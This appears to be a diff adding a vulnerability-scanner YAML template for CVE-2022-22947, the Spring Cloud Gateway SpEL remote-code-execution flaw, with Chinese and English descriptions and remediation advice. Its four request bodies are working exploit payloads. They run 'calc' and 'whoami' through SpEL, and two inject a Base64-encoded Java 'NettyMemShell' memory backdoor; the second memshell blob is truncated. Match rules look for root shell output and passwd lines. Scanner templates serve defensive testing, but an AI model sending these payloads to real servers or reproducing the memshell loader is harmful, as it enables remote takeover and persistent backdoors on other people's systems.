@@ -1,0 +1,211 @@
+Id:
+VulnIde: 'vuln-Tss-5314'
+Name: 'cve-2022-22947-Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）'
+CVEId: 'cve-2022-22947'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/actuator/gateway/routes/test2'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {
+      "id": "test2",
+      "predicates": [{
+      "name": "Path",
+      "args": {"_genkey_0":"/test2"}
+      }],
+      "filters":[{
+      "name": "AddResponseHeader",
+      "args": {
+      "name": "Result",
+      "value": "#{T(java.lang.Runtime).getRuntime().exec(\"calc\")}"
+      }
+      }],
+      "uri": "http://127.0.0.1:9999"
+      }]
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/actuator/gateway/routes/test4'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {
+      "id": "test3",
+      "predicates": [{
+      "name": "Path",
+      "args": {"_genkey_0":"/test4"}
+      }],
+      "filters":[{
+      "name": "AddResponseHeader",
+      "args": {
+      "name": "Result",
+      "value": "#{T(java.util.Base64).getEncoder().encodeToString(T(java.lang.Runtime).getRuntime().exec(new String[]{\"whoami\"}).getInputStream().readAllBytes())}"
+      }
+      }],
+      "uri": "http://127.0.0.1:9999/test4",
+      "order": 0
+      }]
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/actuator/gateway/routes/test5'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {
+      "id": "test5",
+      "predicates": [{
+      "name": "Path",
+      "args": {"_genkey_0":"/test5"}
+      }],
+      "filters":[{
+      "name": "AddResponseHeader",
+      "args": {
+      "name": "Result",
+      "value": "#{T(org.springframework.cglib.core.ReflectUtils).defineClass(\"NettyMemShell\",T(org.springframework.util.Base64Utils).decodeFromString(\"yv66vgAAADcBFAoAQQB8CA...\"),new javax.management.loading.MLet(new java.net.URL[0],T(java.lang.Thread).currentThread().getContextClassLoader())).doInject()}"
+      }
+      }],
+      "uri": "http://127.0.0.1:9999/test5",
+      "order": 0
+      }]
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/actuator/gateway/routes/test6'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {
+      "id": "test6",
+      "predicates": [{
+      "name": "Path",
+      "args": {"_genkey_0":"/test6"}
+      }],
+      "filters":[{
+      "name": "AddResponseHeader",
+      "args": {
+      "name": "Result",
+      "value": "#{T(org.springframework.cglib.core.ReflectUtils).defineClass(\"NettyMemShell\",T(org.springframework.util.Base64Utils).decodeFromString(\"yv66vgAAADcAigoABgBHCABICgAGAEkIADAHAEoHAEsHAEwHAE0KAAUATgoABwBPBwBQCAAyBwBRBwBSCgAOAEcIAFMKAA4AVAcAVQcAVgoAEgBXCABYCgAIAFkKAAsARwoABwBaCABbBwBcCABdBwBeCgBfAGAKAF8AYQoAYgBjCgAcAGQIAGUKABwAZgoAHABnBwBoCQBpAGoKACQAawEABjxpbml0PgEAAygpVgEABENvZGUBAA9MaW5lTnVtYmVyVGFibGUBABJMb2NhbFZhcmlhYmxlVGFibGUBAAR0aGlzAQAeTFNwcmluZ1JlcXVlc3RNYXBwaW5nTWVtc2hlbGw7AQAIZG9JbmplY3QBACYoTGphdmEvbGFuZy9PYmplY3Q7KUxqYXZhL2xhbmcvU3RyaW5nOwEAFXJlZ2lzdGVySGFuZGxlck1ldGhvZAEAGkxqYXZhL2xhbmcvcmVmbGVjdC9NZXRob2Q7AQAOZXhlY3V0ZUNvbW1hbmQBAAtwYXRoUGF0dGVybgEAMkxvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi91dGlsL3BhdHRlcm4vUGF0aFBhdHRlcm47AQAYcGF0dGVybnNSZXF1ZXN0Q29uZGl0aW9uAQBMTG9yZy9zcHJpbmdmcmFtZXdvcmsvd2ViL3JlYWN0aXZlL3Jlc3VsdC9jb25kaXRpb24vUGF0dGVybnNSZXF1ZXN0Q29uZGl0aW9uOwEAEnJlcXVlc3RNYXBwaW5nSW5mbwEAQ0xvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi9yZWFjdGl2ZS9yZXN1bHQvbWV0aG9kL1JlcXVlc3RNYXBwaW5nSW5mbzsBAAFlAQAVTGphdmEvbGFuZy9FeGNlcHRpb247AQAccmVxdWVzdE1hcHBpbmdIYW5kbGVyTWFwcGluZwEAEkxqYXZhL2xhbmcvT2JqZWN0OwEAA21zZwEAEkxqYXZhL2xhbmcvU3RyaW5nOwEADVN0YWNrTWFwVGFibGUBAD0oTGphdmEvbGFuZy9TdHJpbmc7KUxvcmcvc3ByaW5nZnJhbWV3b3JrL2h0dHAvUmVzcG9uc2VFbnRpdHk7AQADY21kAQAKZXhlY1Jlc3VsdAEACkV4Y2VwdGlvbnMHAGwBAApTb3VyY2VGaWxlAQAhU3ByaW5nUmVxdWVzdE1hcHBpbmdNZW1zaGVsbC5qYXZhDAAnACgBAAxpbmplY3Qtc3RhcnQMAG0AbgEAD2phdmEvbGFuZy9DbGFzcwEAEGphdmEvbGFuZy9PYmplY3QBABhqYXZhL2xhbmcvcmVmbGVjdC9NZXRob2QBAEFvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi9yZWFjdGl2ZS9yZXN1bHQvbWV0aG9kL1JlcXVlc3RNYXBwaW5nSW5mbwwAbwBwDABxAHIBABxTcHJpbmdSZXF1ZXN0TWFwcGluZ01lbXNoZWxsAQAQamF2YS9sYW5nL1N0cmluZwEANm9yZy9zcHJpbmdmcmFtZXdvcmsvd2ViL3V0aWwvcGF0dGVybi9QYXRoUGF0dGVyblBhcnNlcgEAAi8qDABzAHQBAEpvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi9yZWFjdGl2ZS9yZXN1bHQvY29uZGl0aW9uL1BhdHRlcm5zUmVxdWVzdENvbmRpdGlvbgEAMG9yZy9zcHJpbmdmcmFtZXdvcmsvd2ViL3V0aWwvcGF0dGVybi9QYXRoUGF0dGVybgwAJwB1AQAADAAnAHYMAHcAeAEADmluamVjdC1zdWNjZXNzAQATamF2YS9sYW5nL0V4Y2VwdGlvbgEADGluamVjdC1lcnJvcgEAEWphdmEvdXRpbC9TY2FubmVyBwB5DAB6AHsMAHwAfQcAfgwAfwCADAAnAIEBAAJcQQwAggCDDACEAIUBACdvcmcvc3ByaW5nZnJhbWV3b3JrL2h0dHAvUmVzcG9uc2VFbnRpdHkHAIYMAIcAiAwAJwCJAQATamF2YS9pby9JT0V4Y2VwdGlvbgEACGdldENsYXNzAQATKClMamF2YS9sYW5nL0NsYXNzOwEAEWdldERlY2xhcmVkTWV0aG9kAQBAKExqYXZhL2xhbmcvU3RyaW5nO1tMamF2YS9sYW5nL0NsYXNzOylMamF2YS9sYW5nL3JlZmxlY3QvTWV0aG9kOwEADXNldEFjY2Vzc2libGUBAAQoWilWAQAFcGFyc2UBAEYoTGphdmEvbGFuZy9TdHJpbmc7KUxvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi91dGlsL3BhdHRlcm4vUGF0aFBhdHRlcm47AQA2KFtMb3JnL3NwcmluZ2ZyYW1ld29yay93ZWIvdXRpbC9wYXR0ZXJuL1BhdGhQYXR0ZXJuOylWAQIkKExqYXZhL2xhbmcvU3RyaW5nO0xvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi9yZWFjdGl2ZS9yZXN1bHQvY29uZGl0aW9uL1BhdHRlcm5zUmVxdWVzdENvbmRpdGlvbjtMb3JnL3NwcmluZ2ZyYW1ld29yay93ZWIvcmVhY3RpdmUvcmVzdWx0L2NvbmRpdGlvbi9SZXF1ZXN0TWV0aG9kc1JlcXVlc3RDb25kaXRpb247TG9yZy9zcHJpbmdmcmFtZXdvcmsvd2ViL3JlYWN0aXZlL3Jlc3VsdC9jb25kaXRpb24vUGFyYW1zUmVxdWVzdENvbmRpdGlvbjtMb3JnL3NwcmluZ2ZyYW1ld29yay93ZWIvcmVhY3RpdmUvcmVzdWx0L2NvbmRpdGlvbi9IZWFkZXJzUmVxdWVzdENvbmRpdGlvbjtMb3JnL3NwcmluZ2ZyYW1ld29yay93ZWIvcmVhY3RpdmUvcmVzdWx0L2NvbmRpdGlvbi9Db25zdW1lc1JlcXVlc3RDb25kaXRpb247TG9yZy9zcHJpbmdmcmFtZXdvcmsvd2ViL3JlYWN0aXZlL3Jlc3VsdC9jb25kaXRpb24vUHJvZHVjZXNSZXF1ZXN0Q29uZGl0aW9uO0xvcmcvc3ByaW5nZnJhbWV3b3JrL3dlYi9yZWFjdGl2ZS9yZXN1bHQvY29uZGl0aW9uL1JlcXVlc3RDb25kaXRpb247KVYBAAZpbnZva2UBADkoTGphdmEvbGFuZy9PYmplY3Q7W0xqYXZhL2xhbmcvT2JqZWN0OylMamF2YS9sYW5nL09iamVjdDsBABFqYXZhL2xhbmcvUnVudGltZQEACmdldFJ1bnRpbWUBABUoKUxqYXZhL2xhbmcvUnVudGltZTsBAARleGVjAQAnKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS9sYW5nL1Byb2Nlc3M7AQARamF2YS9sYW5nL1Byb2Nlc3MBAA5nZXRJbnB1dFN0cmVhbQEAFygpTGphdmEvaW8vSW5wdXRTdHJlYW07AQAYKExqYXZhL2lvL0lucHV0U3RyZWFtOylWAQAMdXNlRGVsaW1pdGVyAQAnKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS91dGlsL1NjYW5uZXI7AQAEbmV4dAEAFCgpTGphdmEvbGFuZy9TdHJpbmc7AQAjb3JnL3NwcmluZ2ZyYW1ld29yay9odHRwL0h0dHBTdGF0dXMBAAJPSwEAJUxvc
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2022-22947-Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E漏洞简介%3C/h2%3E
+  %3Cp%3ESpring Cloud Gateway 是 Spring Cloud 的一个全新项目，该项目是基于 Spring 5.0，Spring Boot 2.0 和 Project Reactor 等技术开发的网关，它旨在为微服务架构提供一种简单有效的统一的API路由管理方式。%3Cbr%3E
+  前段时间springCloud Gateway被爆致命RCE %3Ca href="https://spring.io/blog/2022/03/01/spring-cloud-gateway-cve-reports-published"%3ECVE%3C/a%3E ,cve信息显示当应用程序启用和暴露Spring Cloud Gateway的Gateway Actuator endpoint时，会受到远程代码注入攻击，攻击者发送恶意请求从而可远程执行任意代码。目前受影响的版本如下：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E3.1.0%3C/li%3E
+  %3Cli%3E3.0.0 至 3.0.6%3C/li%3E
+  %3Cli%3EOlder, unsupported versions are also affected%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E本次分析通过复现该CVE学习漏洞原理以及更进一步的利用方式。%3C/p%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3E使用如下依赖创建一个maven工程:%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<dependency>
+   <groupId>org.springframework.cloud</groupId>
+   <artifactId>spring-cloud-gateway-server</artifactId>
+   <version>3.0.6</version>
+  </dependency>
+  <dependency>
+   <groupId>org.springframework.cloud</groupId>
+   <artifactId>spring-cloud-starter-gateway</artifactId>
+   <version>3.0.6</version>
+  </dependency>
+  <dependency>
+   <groupId>org.springframework.boot</groupId>
+   <artifactId>spring-boot-starter-actuator</artifactId>
+   <version>2.5.9</version>
+  </dependency>
+  %3C/pre%3E
+  %3Cp%3E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8870）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108870
+  https://github.com/Enokiy/cve-2022-22947-springcloud-gateway
+  https://spring.io/blog/2022/03/01/spring-cloud-gateway-cve-reports-published
+  https://docs.spring.io/spring-boot/docs/current/reference/html/actuator.html#actuator.endpoints
+  https://docs.spring.io/spring-cloud-gateway/docs/3.0.4/reference/html/#actuator-api
+PocType: yaml
+PocNum: 4
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2022-22947-Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）
+    Description: |
+      【语料描述】cve-2022-22947-Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E漏洞简介%3C/h2%3E
+      %3Cp%3ESpring Cloud Gateway 是 Spring Cloud 的一个全新项目，该项目是基于 Spring 5.0，Spring Boot 2.0 和 Project Reactor 等技术开发的网关，它旨在为微服务架构提供一种简单有效的统一的API路由管理方式。%3Cbr%3E
+      前段时间springCloud Gateway被爆致命RCE %3Ca href="https://spring.io/blog/2022/03/01/spring-cloud-gateway-cve-reports-published"%3ECVE%3C/a%3E ,cve信息显示当应用程序启用和暴露Spring Cloud Gateway的Gateway Actuator endpoint时，会受到远程代码注入攻击，攻击者发送恶意请求从而可远程执行任意代码。目前受影响的版本如下：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E3.1.0%3C/li%3E
+      %3Cli%3E3.0.0 至 3.0.6%3C/li%3E
+      %3Cli%3EOlder, unsupported versions are also affected%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E本次分析通过复现该CVE学习漏洞原理以及更进一步的利用方式。%3C/p%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3E使用如下依赖创建一个maven工程:%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<dependency>
+       <groupId>org.springframework.cloud</groupId>
+       <artifactId>spring-cloud-gateway-server</artifactId>
+       <version>3.0.6</version>
+      </dependency>
+      <dependency>
+       <groupId>org.springframework.cloud</groupId>
+       <artifactId>spring-cloud-starter-gateway</artifactId>
+       <version>3.0.6</version>
+      </dependency>
+      <dependency>
+       <groupId>org.springframework.boot</groupId>
+       <artifactId>spring-boot-starter-actuator</artifactId>
+       <version>2.5.9</version>
+      </dependency>
+      %3C/pre%3E
+      %3Cp%3E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8870）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8870)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8870). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
